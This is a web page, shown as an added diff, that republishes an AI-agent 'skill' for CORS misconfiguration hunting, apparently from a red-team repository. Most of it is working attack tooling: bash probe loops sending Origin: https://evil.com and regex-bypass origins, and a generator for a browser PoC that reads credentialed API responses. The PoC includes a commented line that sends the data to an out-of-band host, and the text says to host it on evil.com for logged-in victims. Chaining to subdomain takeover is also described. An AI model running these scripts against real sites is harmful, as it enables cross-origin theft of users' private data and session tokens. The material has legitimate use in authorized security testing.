@@ -1,0 +1,246 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Use when a bounded list of authorized API endpoints needs consistent CORS triage before browser validation.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Multi-Endpoint CORS Triage · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Multi-Endpoint CORS Triage</h1>
+<p class="lede">Use when a bounded list of authorized API endpoints needs consistent CORS triage before browser validation.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-cors-chain-automation-26c9809006/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-cors-chain-automation-26c9809006-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/cors-chain-automation/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/cors-chain-automation/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>Use when you have a list of API endpoints or target domains and need to systematically find credential-exploitable CORS misconfigurations at scale. Distinguishes the 3 exploitable patterns (reflect-any-origin + credentials, null-origin trust, subdomain-regex bypass) from false positives (ACAO: * alone, ACAC without reflected origin, same-origin-only). Generates ready-to-use browser PoC HTML files for confirmed findings.</p><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>gf</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# WRONG — tests only /users:
+curl --max-time 30 --connect-timeout 10 -sk -I &quot;https://$TARGET/wp-json/wp/v2/users&quot; -H &quot;Origin: https://evil.com&quot; | grep -i &quot;access-control&quot;
+
+# CORRECT — test ALL endpoints:
+for ep in /wp-json/wp/v2/users /wp-json/wp/v2/posts /wp-json/wp/v2/pages \
+  /wp-json/wp/v2/media /wp-json/wp/v2/comments /wp-json/wp/v2/statuses \
+  /wp-json/wp/v2/tags /wp-json/wp/v2/categories /wp-json/wp/v2/settings \
+  /wp-json/wc/v3/products /wp-json/gf/v2/forms /wp-json/wp-site-health/v1; do
+  cors=$(curl --max-time 30 --connect-timeout 10 -sk -I &quot;https://$TARGET${ep}&quot; -H &quot;Origin: https://evil.com&quot; 2&gt;/dev/null | grep -iE &quot;access-control-allow-origin|access-control-allow-credentials&quot;)
+  code=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$TARGET${ep}&quot; -H &quot;Origin: https://evil.com&quot; 2&gt;/dev/null)
+  echo &quot;${ep} — HTTP ${code} | ${cors:-NO CORS}&quot;
+done</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>CORS Variations</h4><p>|</p><h3>| Variation | Initial signal | Required follow-up |</h3><p>|---|-----------|----------------|--------------------| | V1 | Origin reflection with credentials | Reflected origin and <code>ACAC: true</code> | Credentialed browser reads protected data | | V2 | Null-origin trust | <code>ACAO: null</code> and <code>ACAC: true</code> | Sandboxed browser proof | | V3 | Wildcard without credentials | <code>ACAO: *</code> | Determine whether the data is already public | | V4 | Credentialed preflight | OPTIONS accepts origin and method | Actual browser request succeeds | | V5 | Protected-route CORS | CORS appears on a 401 or 403 | Approved session returns protected data | | V6 | Broad origin reflection | Several unrelated origins are reflected | Controlled-origin browser proof | | V7 | Namespace-specific CORS | Only one API or plugin namespace reflects | Validate that namespace&#x27;s data or action | | V8 | Environment-specific CORS | Policies differ across environments | Demonstrate impact within scope |</p><h5>Critical Implementation Lesson — Test ALL Endpoints, Not Just /users</h5><p>Do not infer policy for an entire application from one route. Test the bounded set of endpoints supported by the application map:</p><pre><code class="language-bash"># WRONG — tests only /users:
+curl --max-time 30 --connect-timeout 10 -sk -I &quot;https://$TARGET/wp-json/wp/v2/users&quot; -H &quot;Origin: https://evil.com&quot; | grep -i &quot;access-control&quot;
+
+# CORRECT — test ALL endpoints:
+for ep in /wp-json/wp/v2/users /wp-json/wp/v2/posts /wp-json/wp/v2/pages \
+  /wp-json/wp/v2/media /wp-json/wp/v2/comments /wp-json/wp/v2/statuses \
+  /wp-json/wp/v2/tags /wp-json/wp/v2/categories /wp-json/wp/v2/settings \
+  /wp-json/wc/v3/products /wp-json/gf/v2/forms /wp-json/wp-site-health/v1; do
+  cors=$(curl --max-time 30 --connect-timeout 10 -sk -I &quot;https://$TARGET${ep}&quot; -H &quot;Origin: https://evil.com&quot; 2&gt;/dev/null | grep -iE &quot;access-control-allow-origin|access-control-allow-credentials&quot;)
+  code=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$TARGET${ep}&quot; -H &quot;Origin: https://evil.com&quot; 2&gt;/dev/null)
+  echo &quot;${ep} — HTTP ${code} | ${cors:-NO CORS}&quot;
+done</code></pre><p>Even endpoints returning 401/403 (auth required) still emit CORS headers — and if an admin is logged in, those 401s become 200s with sensitive data readable cross-origin.</p><h5>CORS on OPTIONS Preflight (V4)</h5><p>Some sites only leak CORS headers on OPTIONS preflight, not on GET. Always test both:</p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk -X OPTIONS &quot;https://$TARGET/wp-json/wp/v2/users&quot; \
+  -H &quot;Origin: https://evil.com&quot; \
+  -H &quot;Access-Control-Request-Method: GET&quot; | grep -iE &quot;access-control&quot;</code></pre><h5>Null Origin Testing (V2)</h5><p>Sandboxed iframes send <code>Origin: null</code>. Some sites whitelist it. Test explicitly:</p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk -I &quot;https://$TARGET/wp-json/wp/v2/users&quot; -H &quot;Origin: null&quot; | grep -iE &quot;access-control&quot;</code></pre><pre><code class="language-bash"># Quick triage: probe 3 CORS patterns on a target
+curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://$TARGET/api/me&quot; \
+  -H &quot;Origin: https://evil.com&quot; \
+  -H &quot;Cookie: $COOKIE&quot; | grep -i &quot;access-control&quot;
+
+curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://$TARGET/api/me&quot; \
+  -H &quot;Origin: null&quot; \
+  -H &quot;Cookie: $COOKIE&quot; | grep -i &quot;access-control&quot;
+
+# Multiple origins test
+for origin in &quot;https://evil.com&quot; &quot;https://eviltarget.com&quot; &quot;https://x.target.com.evil.com&quot;; do
+  echo &quot;=== $origin ===&quot;
+  curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://$TARGET/api/me&quot; -H &quot;Origin: $origin&quot; -H &quot;Cookie: $COOKIE&quot; | grep -i &quot;access-control&quot;
+done</code></pre><h4>Step-by-Step</h4><h5>Phase 1 — Endpoint Discovery</h5><pre><code class="language-bash">#!/bin/bash
+# cors-endpoint-discovery.sh - Find CORS-emitting endpoints
+TARGET=&quot;$1&quot;
+ENDPOINTS=(
+  &quot;/api/me&quot; &quot;/api/user&quot; &quot;/api/profile&quot; &quot;/api/session&quot; &quot;/api/tokens&quot;
+  &quot;/api/csrf&quot; &quot;/api/account&quot; &quot;/api/settings&quot; &quot;/api/config&quot;
+  &quot;/api/v1/me&quot; &quot;/api/v1/user&quot; &quot;/api/v1/profile&quot;
+  &quot;/wp-json/wp/v2/users&quot; &quot;/wp-json/wp/v2/posts&quot;
+  &quot;/graphql&quot; &quot;/v1/graphql&quot;
+  &quot;/.well-known/openid-configuration&quot;
+)
+
+for endpoint in &quot;${ENDPOINTS[@]}&quot;; do
+  result=$(curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://$TARGET$endpoint&quot; \
+    -H &quot;Origin: https://evil.com&quot; -H &quot;Cookie: $COOKIE&quot; 2&gt;/dev/null | grep -i &quot;access-control&quot;)
+  [ -n &quot;$result&quot; ] &amp;&amp; echo &quot;=== $endpoint ===&quot; &amp;&amp; echo &quot;$result&quot;
+done</code></pre><h5>Phase 2 — Automated CORS Probe (3 patterns)</h5><pre><code class="language-bash">#!/bin/bash
+# cors-probe.sh - Test 3 exploitable CORS patterns on each endpoint
+TARGET=&quot;$1&quot;
+COOKIE=&quot;${2:-}&quot;
+PATTERNS=(
+  &quot;https://evil.com&quot;
+  &quot;https://eviltarget.com&quot;
+  &quot;https://x.target.com.evil.com&quot;
+  &quot;null&quot;
+)
+RESULTS_FILE=&quot;/tmp/cors_results_${TARGET//\//_}.txt&quot;
+
+echo &quot;CORS Probe Results for $TARGET&quot; &gt; &quot;$RESULTS_FILE&quot;
+echo &quot;Cookie: ${COOKIE:+present}&quot; &gt;&gt; &quot;$RESULTS_FILE&quot;
+
+for origin in &quot;${PATTERNS[@]}&quot;; do
+  echo -e &quot;\n--- Origin: $origin ---&quot; &gt;&gt; &quot;$RESULTS_FILE&quot;
+
+  # Test multiple endpoints
+  for ep in /api/me /api/user /api/profile /api/session /api/tokens /api/csrf; do
+    response=$(curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://$TARGET$ep&quot; \
+      -H &quot;Origin: $origin&quot; ${COOKIE:+-H &quot;Cookie: $COOKIE&quot;} 2&gt;/dev/null)
+
+    acao=$(echo &quot;$response&quot; | grep -i &quot;access-control-allow-origin&quot; | tr -d &#x27;\r&#x27;)
+    acac=$(echo &quot;$response&quot; | grep -i &quot;access-control-allow-credentials&quot; | tr -d &#x27;\r&#x27;)
+
+    [ -n &quot;$acao&quot; ] &amp;&amp; echo &quot;  $ep → $acao | ${acac:-no ACAC}&quot; &gt;&gt; &quot;$RESULTS_FILE&quot;
+  done
+done
+
+echo &quot;Results written to $RESULTS_FILE&quot;</code></pre><h5>Phase 3 — Subdomain Regex Bypass Classification</h5><pre><code class="language-bash">#!/bin/bash
+# cors-regex-classifier.sh - Identify the EXACT regex flaw
+# Usage: ./cors-regex-classifier.sh target.com
+
+TARGET=&quot;$1&quot;
+ENDPOINT=&quot;/api/me&quot;
+
+# Test each bypass class
+declare -A TESTS
+TESTS[&quot;Standard-subdomain&quot;]=&quot;https://evil.$TARGET&quot;
+TESTS[&quot;Missing-dot-separator&quot;]=&quot;https://evil${TARGET}&quot;
+TESTS[&quot;Missing-end-anchor&quot;]=&quot;https://x.$TARGET.evil.com&quot;
+TESTS[&quot;Prefix-only&quot;]=&quot;https://$TARGET.evil.com&quot;
+TESTS[&quot;Backtick-bypass&quot;]=&quot;https://$TARGET%60.evil.com&quot;
+TESTS[&quot;Null-origin&quot;]=&quot;null&quot;
+
+echo &quot;=== CORS Regex Classification for $TARGET ===&quot;
+for test_name in &quot;${!TESTS[@]}&quot;; do
+  origin=&quot;${TESTS[$test_name]}&quot;
+  result=$(curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://$TARGET$ENDPOINT&quot; \
+    -H &quot;Origin: $origin&quot; -H &quot;Cookie: $COOKIE&quot; 2&gt;/dev/null | grep -i &quot;access-control-allow-origin&quot;)
+  echo &quot;[$test_name] Origin: $origin → ${result:-NO MATCH}&quot;
+done</code></pre><h5>Phase 4 — Browser PoC Generation</h5><pre><code class="language-bash">#!/bin/bash
+# cors-poc-generator.sh - Generate browser PoC HTML for confirmed findings
+# Usage: ./cors-poc-generator.sh target.com /api/me &quot;eyJhbGci...&quot;
+
+TARGET=&quot;$1&quot;
+ENDPOINT=&quot;$2&quot;
+SESSION_HINT=&quot;${3:-}&quot;
+DATE=$(date +%Y%m%d)
+POC_FILE=&quot;poc-cors-${TARGET}-${DATE}.html&quot;
+
+cat &gt; &quot;$POC_FILE&quot; &lt;&lt; POCEOF
+&lt;!doctype html&gt;
+&lt;html&gt;
+&lt;head&gt;&lt;title&gt;CORS PoC — ${TARGET}${ENDPOINT}&lt;/title&gt;&lt;/head&gt;
+&lt;body&gt;
+&lt;h2&gt;CORS Credential Read PoC&lt;/h2&gt;
+&lt;p&gt;Target: &lt;code&gt;https://${TARGET}${ENDPOINT}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;Date: ${DATE}&lt;/p&gt;
+${SESSION_HINT:+&lt;p&gt;Session hint: &lt;code&gt;${SESSION_HINT}&lt;/code&gt;&lt;/p&gt;}
+&lt;pre id=&quot;out&quot;&gt;Loading...&lt;/pre&gt;
+&lt;hr&gt;
+&lt;h3&gt;Results:&lt;/h3&gt;
+&lt;script&gt;
+(async () =&gt; {
+  const out = document.getElementById(&#x27;out&#x27;);
+  const results = [];
+
+  try {
+    let r = await fetch(&#x27;https://${TARGET}${ENDPOINT}&#x27;, {credentials: &#x27;include&#x27;});
+    let d = await r.text();
+    results.push(&#x27;STATUS: &#x27; + r.status);
+    results.push(&#x27;BODY: &#x27; + d.substring(0, 500));
+
+    // OOB exfil (uncomment for proof)
+    // await fetch(&#x27;https://OOB-ID.oastify.com/exfil?d=&#x27; + btoa(d));
+  } catch(e) {
+    results.push(&#x27;BLOCKED: &#x27; + e.message);
+  }
+
+  out.textContent = results.join(&#x27;\\n&#x27;);
+
+  // Additional endpoints
+  const extraEndpoints = [&#x27;/api/user&#x27;, &#x27;/api/session&#x27;, &#x27;/api/tokens&#x27;];
+  for (const ep of extraEndpoints) {
+    try {
+      let r = await fetch(&#x27;https://${TARGET}&#x27; + ep, {credentials: &#x27;include&#x27;});
+      let d = await r.text();
+      results.push(&#x27;--- &#x27; + ep + &#x27; ---&#x27;);
+      results.push(&#x27;STATUS: &#x27; + r.status);
+      results.push(&#x27;BODY: &#x27; + d.substring(0, 300));
+    } catch(e) {
+      results.push(&#x27;--- &#x27; + ep + &#x27; --- BLOCKED&#x27;);
+    }
+  }
+  out.textContent = results.join(&#x27;\\n&#x27;);
+})();
+&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+POCEOF
+
+echo &quot;[+] PoC written to: $POC_FILE&quot;
+echo &quot;    Host this on evil.com and visit while logged into $TARGET&quot;</code></pre><h5>Phase 5 — Bulk Cross-Referencing with Subdomain Takeover</h5><pre><code class="language-bash">#!/bin/bash
+# cors-bulk-chainer.sh - Find targets where CORS + subdomain takeover chain
+# Reads CORS results and subdomain takeover fingerprints, finds overlaps
+
+CORS_RESULTS=&quot;$1&quot;
+SUB_RESULTS=&quot;$2&quot;
+
+echo &quot;=== CORS + Subdomain Takeover Chain Candidates ===&quot;
+while read line; do
+  target=$(echo &quot;$line&quot; | awk &#x27;{print $1}&#x27;)
+  cors_type=$(echo &quot;$line&quot; | awk &#x27;{print $2}&#x27;)
+  sub_status=$(grep &quot;$target&quot; &quot;$SUB_RESULTS&quot; 2&gt;/dev/null | head -1)
+
+  if [ -n &quot;$sub_status&quot; ]; then
+    echo &quot;[CHAIN] $target — CORS: $cors_type | Subdomain: $sub_status&quot;
+    echo &quot;  -&gt; If CORS trusts *.$target and a subdomain is takeoverable: Critical chain&quot;
+  fi
+done &lt; &quot;$CORS_RESULTS&quot;</code></pre><h4>Pitfalls</h4><ul><li><strong>Testing only /users endpoint</strong> — the #1 CORS detection mistake. CORS credential reflection on WordPress affects ALL REST endpoints, not just users. Test <code>/wp/v2/users</code>, <code>/wp/v2/posts</code>, <code>/wp/v2/pages</code>, <code>/wp/v2/media</code>, and plugin-specific namespaces.</li><li><strong>Confusing ACAO:* alone with exploitable CORS</strong> — <code>Access-Control-Allow-Origin: *</code> without <code>Access-Control-Allow-Credentials: true</code> is safe. Only origin-reflection + credentials is exploitable.</li><li><strong>Skipping OPTIONS preflight</strong> — some sites only emit CORS headers on OPTIONS, not GET. Always test both methods.</li><li><strong>Missing null-origin test</strong> — sandboxed iframes send <code>Origin: null</code>. Some sites whitelist it. Test explicitly.</li><li><strong>Single-origin test</strong> — testing only <code>Origin: https://evil.com</code> misses multi-origin reflection patterns. Test at least 4 patterns: evil.com, subdomain bypass, null, and preflight.</li><li><strong>Auth-required endpoints still leak</strong> — even 401/403 responses can emit CORS headers. If an admin is logged in, those become 200s with cross-origin readable data.</li><li><strong>Staging-only CORS not documented</strong> — if CORS is only exploitable on staging, document this clearly. Production may have different controls.</li><li><strong>Browser PoC without credentials:include</strong> — the generated PoC must use <code>credentials: &#x27;include&#x27;</code> or the browser won&#x27;t send cookies and the attack won&#x27;t work.</li><li><strong>Shell loops for &gt;5 endpoint iterations</strong> — zsh array expansion can silently fail. Use Python for bulk CORS probing beyond 5 endpoints.</li></ul><hr><h4>Attack Surface Signals</h4><ul><li>Endpoints returning <code>Access-Control-Allow-Origin</code> header</li><li>Cookie-authenticated API endpoints (PII, tokens, CSRF tokens in response body)</li><li>WordPress REST API endpoints (<code>/wp-json/wp/v2/users</code>, <code>/wp-json/wp/v2/posts</code>)</li><li>SPAs with client-side API calls (Next.js, React, Vue)</li></ul><h4>Reference Files</h4><h4>Common Root Causes</h4><ol><li><strong>Reflect-any-origin with credentials</strong> — server echoes <code>Origin</code> header and sets <code>ACAC: true</code></li><li><strong>Null-origin trust</strong> — server whitelists <code>null</code> origin, exploitable via sandboxed iframe</li><li><strong>Subdomain regex flaws</strong> — unescaped dots, missing end-anchors, missing prefix dots</li><li><strong>Origin header completely missing from validation</strong> — all origins accepted</li><li><strong>Pre-flight (OPTIONS) gating bypass</strong> — OPTIONS allows arbitrary methods/headers</li></ol><h4>Bypass Techniques</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Regex Flaw</th><th scope="col" style="text-align:left">Payload</th><th scope="col" style="text-align:left">Why</th></tr></thead><tbody><tr><td style="text-align:left">Missing dot before domain</td><td style="text-align:left"><code>https://eviltarget.com</code></td><td style="text-align:left"><code>.*target\\.com$</code> matches <code>eviltarget.com</code></td></tr><tr><td style="text-align:left">Missing end-anchor <code>$</code></td><td style="text-align:left"><code>https://x.target.com.evil.com</code></td><td style="text-align:left">regex matches prefix only</td></tr><tr><td style="text-align:left">Unescaped dot (<code>.</code> = any char)</td><td style="text-align:left"><code>https://xtargetXcom</code></td><td style="text-align:left"><code>.</code> matches any single char</td></tr><tr><td style="text-align:left">Prefix-only (no <code>$</code>)</td><td style="text-align:left"><code>https://target.com.evil.com</code></td><td style="text-align:left">matches start of string</td></tr><tr><td style="text-align:left">Null trust</td><td style="text-align:left">sandboxed iframe + <code>data:</code> URI</td><td style="text-align:left"><code>Origin: null</code> sent automatically</td></tr></tbody></table></div><h4>Real Examples</h4><p>From field recon across 58 companies:</p><ul><li>5/7 deep targets had CORS credential reflection on WP REST API (reflect-any-origin + ACAC)</li><li>All 5 allowed credentialed cross-origin read of user lists, post content, and media files</li><li>CORS findings chained to subdomain takeover → full same-origin JS execution</li></ul><h4>Verification</h4><p>Run this self-test to confirm CORS probing works:</p><ol><li><strong>Basic CORS probe</strong> — test origin reflection on a known endpoint:<br>```bash<br>curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://httpbin.org/get&quot; -H &quot;Origin: https://evil.com&quot; | grep -i &quot;access-control&quot;<br>```</li><li><strong>OPTIONS preflight test</strong> — confirm preflight probing syntax:<br>```bash<br>curl --max-time 30 --connect-timeout 10 -s -X OPTIONS &quot;https://httpbin.org/get&quot; -H &quot;Origin: https://evil.com&quot; -H &quot;Access-Control-Request-Method: GET&quot; -D - -o /dev/null | head -5<br>```</li><li><strong>Null origin test</strong> — confirm null origin syntax:<br>```bash<br>curl --max-time 30 --connect-timeout 10 -s -D - -o /dev/null &quot;https://httpbin.org/get&quot; -H &quot;Origin: null&quot; -w &quot;HTTP %{http_code}</li></ol><p>&quot;</p><pre><code>
+4. **PoC template integrity** — verify the browser PoC template is present:
+   ```bash
+   grep -q &quot;credentials: &#x27;include&#x27;&quot; SKILL.md &amp;&amp; echo &quot;PASS: PoC template includes credentials&quot; || echo &quot;FAIL&quot;
+   grep -q &quot;fetch(&quot; SKILL.md &amp;&amp; echo &quot;PASS: fetch() PoC pattern present&quot; || echo &quot;FAIL&quot;</code></pre><p>All 4 tests verify the core CORS probing capability.</p><hr><h4>Related Skills</h4><ul><li>hunt-cors — underlying CORS hunting methodology</li><li>hunt-subdomain — chain CORS + subdomain takeover for critical</li><li>hunt-xss — browser PoC generation technique</li><li>hunt-csrf — CORS pre-flight bypass chains to CSRF</li><li>hunt-dom — postMessage origin checks relate to CORS origin checks</li><li>hunt-wordpress — WP REST API is the most common CORS source</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/cors-chain-automation">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>cors-chain-automation</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 c04d0b1341a9daa9e976d59b8b81807b5b4c5e7f93fdaff467b5beb934d97814</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
